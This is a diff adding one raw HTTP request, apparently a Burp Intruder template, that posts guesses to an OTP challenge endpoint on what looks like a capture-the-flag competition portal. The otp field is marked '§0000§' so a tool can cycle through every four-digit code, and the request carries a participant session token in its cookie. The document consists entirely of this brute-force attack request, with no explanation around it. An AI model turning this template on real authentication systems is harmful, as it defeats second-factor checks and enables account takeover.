@@ -1,0 +1,21 @@
+POST /phase1/auth/otp_challenge HTTP/1.1
+Host: portal.merdekasiber.com
+Cookie: accessToken=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJwYXJ0aWNpcGFudC0wMzEiLCJyb2xlIjoiUEFSVElDSVBBTlQiLCJpYXQiOjE3Njc1NjEwMDYsImV4cCI6MTc2NzU2MTkwNn0.5YNAfORKUr1imSsOXWLZAjsJGT9Hdkmzvqy6Pgx8Q_I
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:146.0) Gecko/20100101 Firefox/146.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Referer: https://portal.merdekasiber.com/phase1/auth/otp_challenge
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 8
+Origin: https://portal.merdekasiber.com
+Upgrade-Insecure-Requests: 1
+Sec-Fetch-Dest: document
+Sec-Fetch-Mode: navigate
+Sec-Fetch-Site: same-origin
+Sec-Fetch-User: ?1
+Priority: u=0, i
+Te: trailers
+Connection: keep-alive
+
+otp=§0000§
